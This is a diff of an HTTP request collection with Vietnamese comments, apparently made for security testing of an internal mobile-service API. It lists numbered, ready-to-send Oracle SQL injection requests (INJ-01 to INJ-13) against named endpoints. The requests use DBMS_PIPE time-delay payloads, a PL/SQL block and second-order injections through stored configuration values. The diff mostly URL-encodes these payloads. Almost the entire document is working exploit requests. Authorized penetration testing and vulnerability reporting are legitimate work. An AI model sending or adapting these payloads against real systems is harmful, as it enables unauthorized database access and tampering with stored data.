@@ -4,7 +4,7 @@ Host: 10.30.132.82:8081
 Authorization: Bearer <JWT>
 Content-Type: application/x-www-form-urlencoded
 
-data={"sysCode":"('X') OR DBMS_PIPE.RECEIVE_MESSAGE('a',5)=0 OR 1=1"}&isSecurity=0
+data={"sysCode":"('X')+OR+DBMS_PIPE.RECEIVE_MESSAGE('a',5)=0+OR+1=1"}&isSecurity=0
 
 ### INJ-03 — getFieldIdFromOrgPerform
 POST http://10.30.132.82:8081/ServiceMobile_V02/resources/missionAction/getFieldIdFromOrgPerform HTTP/1.1
@@ -12,15 +12,15 @@ Host: 10.30.132.82:8081
 Authorization: Bearer <JWT>
 Content-Type: application/x-www-form-urlencoded
 
-data={"performIds":"-1) OR DBMS_PIPE.RECEIVE_MESSAGE('a',5)=0 -- "}&isSecurity=0
+data={"performIds":"-1)+OR+DBMS_PIPE.RECEIVE_MESSAGE('a',5)=0+--+"}&isSecurity=0
 
-### INJ-12 — supportSystem (chay nguyen PL/SQL; function!=rong -> callProcedure)
+### INJ-12 — supportSystem (function!=rong -> callProcedure)
 POST http://10.30.132.82:8081/ServiceMobile_V02/resources/commentAction/supportSystem HTTP/1.1
 Host: 10.30.132.82:8081
 Authorization: Bearer <JWT>
 Content-Type: application/x-www-form-urlencoded
 
-data={"textId":"DECLARE r NUMBER; BEGIN r:=DBMS_PIPE.RECEIVE_MESSAGE('a',5); END;","function":"1"}&isSecurity=0
+data={"textId":"DECLARE+r+NUMBER;+BEGIN+r:=DBMS_PIPE.RECEIVE_MESSAGE('a',5);+END;","function":"1"}&isSecurity=0
 
 ### INJ-01 — /query  (AUTH = session web, khong phai JWT)
 POST http://10.30.132.82:8081/ServiceMobile_V02/resources/query HTTP/1.1
@@ -28,15 +28,15 @@ Host: 10.30.132.82:8081
 Cookie: JSESSIONID=<session sau login OfficeController>
 Content-Type: application/x-www-form-urlencoded
 
-keyword=SELECT 1 FROM dual WHERE DBMS_PIPE.RECEIVE_MESSAGE('a',5)=0&maxrecord=1
+keyword=SELECT+1+FROM+dual+WHERE+DBMS_PIPE.RECEIVE_MESSAGE('a',5)=0&maxrecord=1
 
-### INJ-04 — updateAdditionalMeetingColumn  [CO GHI; meetingId phai ton tai -> delay chay khi match 1 dong]
+### INJ-04 — updateAdditionalMeetingColumn  [CO GHI; meetingId phai ton tai]
 POST http://10.30.132.82:8081/ServiceMobile_V02/resources/Meeting/updateAdditionalMeetingColumn HTTP/1.1
 Host: 10.30.132.82:8081
 Authorization: Bearer <JWT>
 Content-Type: application/x-www-form-urlencoded
 
-data={"meetingId":"<id ton tai>","columnValues":{"NOTE = (SELECT TO_CHAR(DBMS_PIPE.RECEIVE_MESSAGE('a',5)) FROM dual), CREATED_BY":"<id nguoi tao>"}}&isSecurity=0
+data={"meetingId":"<id_ton_tai>","columnValues":{"NOTE+=+(SELECT+TO_CHAR(DBMS_PIPE.RECEIVE_MESSAGE('a',5))+FROM+dual),+CREATED_BY":"<id_nguoi_tao>"}}&isSecurity=0
 
 ### INJ-05 — addRolesDocType -> getDetail (second-order, 2 buoc) [CO GHI]
 # Buoc 1: luu orgId co delay
@@ -45,15 +45,14 @@ Host: 10.30.132.82:8081
 Authorization: Bearer <JWT>
 Content-Type: application/x-www-form-urlencoded
 
-data={"orgId":"0) OR DBMS_PIPE.RECEIVE_MESSAGE('a',5)=0 -- "}&isSecurity=0
+data={"orgId":"0)+OR+DBMS_PIPE.RECEIVE_MESSAGE('a',5)=0+--+"}&isSecurity=0
 # Buoc 2: POST http://10.30.132.82:8081/ServiceMobile_V02/resources/TypeConfigAction/getDetailUserDocTypeRoleById voi storeDocumentRoleId vua tao -> response tre ~5s
 
-### INJ-13 — put-param (second-order) [CO GHI config - UAT, khoi phuc gia tri goc]
-# Buoc 1: ghi value co delay vao config bi noi vao SQL (vd LIST_SIGN_TIME)
+### INJ-13 — put-param (second-order, JSON body -> KHONG dung +) [CO GHI config - UAT]
 POST http://10.30.132.82:8081/ServiceMobile_V02/resources/api/manager/put-param/<id_LIST_SIGN_TIME> HTTP/1.1
 Host: 10.30.132.82:8081
 Authorization: Bearer <JWT>
 Content-Type: application/json
 
 {"code":"LIST_SIGN_TIME","module":"x","name":"x","value":"0) OR DBMS_PIPE.RECEIVE_MESSAGE('a',5)=0 -- "}
-# Buoc 2: goi API doc LIST_SIGN_TIME (vd POST http://10.30.132.82:8081/ServiceMobile_V02/resources/textAction/searchText) -> response tre ~5s
+# Buoc 2: goi API doc LIST_SIGN_TIME (vd POST .../textAction/searchText) -> response tre ~5s
